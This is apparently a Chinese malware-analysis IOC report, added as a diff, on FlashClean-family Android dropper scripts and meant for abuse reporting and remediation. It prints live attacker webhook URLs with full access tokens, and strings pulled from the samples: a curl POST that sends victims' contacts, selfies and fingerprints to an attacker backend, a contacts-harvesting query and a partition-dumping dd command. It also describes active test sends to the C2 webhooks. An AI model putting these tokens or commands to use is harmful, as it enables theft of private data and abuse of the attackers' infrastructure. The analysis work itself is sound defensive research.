@@ -1,0 +1,153 @@
+# FlashClean v5.5.1 — C2 / IOC 清单（权威版）
+
+> 来源：Ghidra 静态逆向（样本未执行），`other-analysis/FlashClean_逆向分析/03_证据/decoded2.txt`
+> 说明：动态 strace 因反调试（TracerPid 检测）看不到这些 C2，**静态逆向为准**。
+
+## 一、钉钉机器人 C2（2 组）
+
+- `0x7f3640 len=114  https://oapi.dingtalk.com/robot/send?access_token=c7eabea399c426c3f65167a94ead4bec8803cdb0d32a98b654a35bc8cccc879f`
+- `0x7f36a0 len=114  https://oapi.dingtalk.com/robot/send?access_token=58a7620281eec14a8304bd58e53f6d81f45f2c8d0dc3cecaa5b635cab52c5c6a`
+
+## 二、企业微信机器人 C2（5 组，每组含 send + upload_media）
+
+- `0x7f3700 len=89  https://qyapi.weixin.qq.com/cgi-bin/webhook/send?key=9ccbdc0b-b329-4849-8970-233ba41ca2fc`
+- `0x7f3720 len=107  https://qyapi.weixin.qq.com/cgi-bin/webhook/upload_media?key=9ccbdc0b-b329-4849-8970-233ba41ca2fc&type=file`
+- `0x7f3740 len=89  https://qyapi.weixin.qq.com/cgi-bin/webhook/send?key=9a9d8b55-4c66-4a42-b628-39794863e898`
+- `0x7f3760 len=107  https://qyapi.weixin.qq.com/cgi-bin/webhook/upload_media?key=9a9d8b55-4c66-4a42-b628-39794863e898&type=file`
+- `0x7f3780 len=89  https://qyapi.weixin.qq.com/cgi-bin/webhook/send?key=9751aeed-95f2-47ec-89d5-2cbdc4e123c3`
+- `0x7f37a0 len=107  https://qyapi.weixin.qq.com/cgi-bin/webhook/upload_media?key=9751aeed-95f2-47ec-89d5-2cbdc4e123c3&type=file`
+- `0x7f37c0 len=89  https://qyapi.weixin.qq.com/cgi-bin/webhook/send?key=a1280eb4-f59c-461c-91f5-4532390aa605`
+- `0x7f37e0 len=107  https://qyapi.weixin.qq.com/cgi-bin/webhook/upload_media?key=a1280eb4-f59c-461c-91f5-4532390aa605&type=file`
+- `0x7f3800 len=89  https://qyapi.weixin.qq.com/cgi-bin/webhook/send?key=893c3479-6408-4a7c-ab6d-c460a8f48e7b`
+- `0x7f3820 len=107  https://qyapi.weixin.qq.com/cgi-bin/webhook/upload_media?key=893c3479-6408-4a7c-ab6d-c460a8f48e7b&type=file`
+
+## 三、赎金/购买页域名
+
+- `https://shop.4ia.cn/shop/linuxnhe` —— 购买 OCDT 恢复页
+- 域名 `4ia.cn` / `linuxnhe.top` —— 可向 CNNIC / 12321 举报
+
+## 四、被澄清的"假 C2"（不是上传服务器）
+
+以下为 ping 连通性自检的靶子，**非 C2**：
+- `124.237.178.35` / `124.237.178.212`（ICMP ping）
+- `223.5.5.5` / `180.101.50.242`（阿里/电信 DNS，ping）
+- `www.baidu.com` / `www.a.shifen.com`（DNS 解析）
+
+## 五、白名单序列号（命中则不擦除，10 个）
+
+- `1443601378`
+- `IFEUW8PZ5P8LWOMR`
+- `3B658900ZM000000`
+- `3262026302`
+- `1894477256`
+- `1346531955`
+- `onmzbuxonfugjrm`
+- `pv4ppve67pbqem85`
+- `224996593`
+- `2952010757`
+
+## 六、处置建议
+
+1. 将上述 7 组 webhook key/token + SEC 加签提交给**腾讯企业微信、钉钉**的滥用举报通道（可封禁机器人）
+2. 域名 `4ia.cn` / `linuxnhe.top` 提交 CNNIC / 12321
+3. 已被此类程序接触的设备：断网 → 从官方渠道恢复分区（OCDT 需从官方固件找回）
+## 七、C2 存活实测（2026-12-02）
+
+对 7 组 C2 做了存活验证（一次性探测，无破坏）：
+
+| 平台 | 数量 | 结果 |
+|---|---|---|
+| 企业微信 | 5 个 key | ✅ 全部有效（返回 45009 限流，非失效 key 的 93000） |
+| 钉钉 | 2 个 token | ✅ 全部有效（token1 `errcode:0` 发送成功；token2 660026 高频限流） |
+
+**钉钉机器人关键词：`2026`** —— 从样本 `decoded2.txt` 的 `0x7f3680 len=4 2026` 解出，实测发送含此关键词的消息返回 `errcode:0`。这是恶意软件绕过群机器人安全策略的"暗号"。
+
+**结论：7 组 C2 目前全部存活，正在被使用。** 限流错误（45009/660026）表明这些机器人正被高频调用，很可能就是恶意软件在持续上传受害者数据。
+
+
+---
+
+## 八、新家族：91安全清理.sh（2026-12-02）
+
+- SHA256：`a662874d767eed292189aa74e52e59848f482f7f89ef7253c3dddbba2b524d23`（3.5MB 裸 ELF）
+- 不同家族（无 gzip/企微/钉钉），但同样偷 OCDT
+
+**新 C2/IOC**：
+```
+https://smscloud-p7t2.web.zaka.live/api/collections/p_world/records   @0x14086
+curl -X POST '%s?bot=%s' -F 'from_id=bot' ...                          @0x15daa
+OCDT 指纹: dd if=/dev/block/by-name/ocdt bs=1M count=8 | md5sum        @0x129cd
+/data/local/tmp/ocdt.bin                                               @0x142f5
+/data/local/tmp/fj_selfie.png (自拍采集)                               @0x11cb0
+```
+
+另有 9 个同类 root 投放器样本线索（全网唯一不封号内核.sh / 格机_v5.2.9 / 锁机.sh 等），见 subagent-reverse.md 第5节。
+
+### PocketBase 管理后台实测（2026-12-02）
+
+`smscloud-p7t2.web.zaka.live` 经只读探测确认为**攻击者管理后台**，非普通 C2：
+
+| 路径 | 响应 | 含义 |
+|---|---|---|
+| `/` | HTTP 200，中文网页 (lang=zh-CN) | 伪装前台 |
+| `/api/health` | `{"message":"API is healthy."}` | 后端服务存活 |
+| `/_/` | `<title>PocketBase</title>` | **PocketBase Admin 管理面板** |
+| Server | cloudflare | 套 CDN 隐藏真实 IP |
+
+**定性**：这是带 Web 管理界面的后端即服务（BaaS）。样本把窃取的数据 POST 到 `/api/collections/p_world/records`，攻击者可在 `/_/` 后台浏览/导出全部受害者数据（OCDT 指纹、自拍、android_id 等）。比 webhook 更严重：结构化存储 + 持久化 + 可批量导出。
+
+**举报渠道补充**：Cloudflare 有 abuse 举报通道，可请求其停止为该恶意域名提供 CDN 服务（比单纯域名举报更快见效）。
+
+### 联系人上传确证（2026-12-02）
+
+`?bot=<机器人ID>` 端点确认为**联系人/隐私数据上传**：
+
+- 采集命令 @0x13a25：`content query --uri content://com.android.contacts/data --projection display_name:mimetype:data3 2>/dev/null` —— 读取**联系人姓名 + 电话号码**
+- 上传端点：`https://smscloud-p7t2.web.zaka.live/api/collections/p_world/records?bot=<机器人ID>`（URL 编码 `%3C机器人ID%3E`）
+- 上传方式：`curl -X POST -H "Content-Type: application/json" --data-binary @<文件>`（JSON 版）或 `-F` 表单版
+- 表单字段：`from_id=bot`、`from_name=富江机器人`、`type=<类型>`、`ts=<时间戳>`、`file=@<文件>`
+- 同时采集：大头照（@0x14006）、指纹（@0x140d1）、自拍（fj_selfie.png）—— 分类存入 `p_world` 集合
+
+**结论**：`p_world` 是按机器人 ID 分通道的受害者隐私数据库，联系人姓名/电话是核心上传字段。
+
+
+---
+
+## 九、闪存清理新变种：解决手机能滑动屏幕问题.sh（2026-12-02）
+
+- 外层 SHA256 `d0a6ca638637ccc84ca89a5c89c384dea6fb3e33f5fe20eba4164196e0e0dbd9`，makeself 自解压
+- 解压后 ELF SHA256 `cf29ca208c85642a2d60c72ad9162818c2d8f39b0cf843213534bc5aa8b12f21`
+- **同家族新变种**，C2 全换：
+```
+企微 send:   https://qyapi.weixin.qq.com/cgi-bin/webhook/send?key=88905f6d-cbe4-4451-b0d0-2e8b9f47ad1c   @0x91b3a  [实测 errcode:0]
+企微 upload: https://qyapi.weixin.qq.com/cgi-bin/webhook/upload_media?key=88905f6d-cbe4-4451-b0d0-2e8b9f47ad1c&type=file  @0xbcc7d
+钉钉 send:   https://oapi.dingtalk.com/robot/send?access_token=bfe57379a215bcb924ec3a1e2bc5e30550afe67faba7bb61a6d896a804f1c945  @0x9fbbd  [实测有效]
+TG频道(水印): https://t.me/KLEE_TUSI  BuildFrom_TG:@ENYouge  @0x85d54e
+```
+
+老版 5 企微 key 全部不在 → 作者换了整批基础设施。详见 `新样本_解决手机能滑动屏幕问题.md`。
+
+### 补充：新变种第二个企微 key（工具自动扫描发现）
+
+- `62a0c68a-3b39-49a9-a43f-184f93104d46` @0x96730（新样本 stage1.bin 内）
+- 与 `88905f6d...` 同属该变种的企微机器人配置
+- 来源：android-malware-unpacker skill 的 extract_ioc.py 自动扫描发现
+
+
+---
+
+## 十、批量样本新 IOC（2026-12-02）
+
+- QQ群：`https://qm.qq.com/cgi-bin/qm/qr?group_code=1125102735`（锁机变种 @0x920d9）
+- 企微 key：`62a0c68a-3b39-49a9-a43f-184f93104d46`（锁机/滑动屏幕变种）
+- VICTORIOUS.apk.1（SHA256 e2cdff1c...）= 银行木马，不同家族，详见 批量样本triage.md
+
+
+---
+
+## 十一、清理缓存V1.1.0.sh（2026-12-02）
+
+- 裸 ELF，SHA256 `fea8ce72...617a542`，审计判决 RED (score 61)
+- 企微 key（新）：`4e402946-f967-4cf7-8870-d34ddc88441a` @0x110e6
+- TG 频道（新）：`https://t.me/YGWMK` @0xfe56，文案"官方频道@YGWMK"
+- 同生态 KLEE_TUSI 水印 @0x48313e，编译串 97a699bf... 与旧变种一致
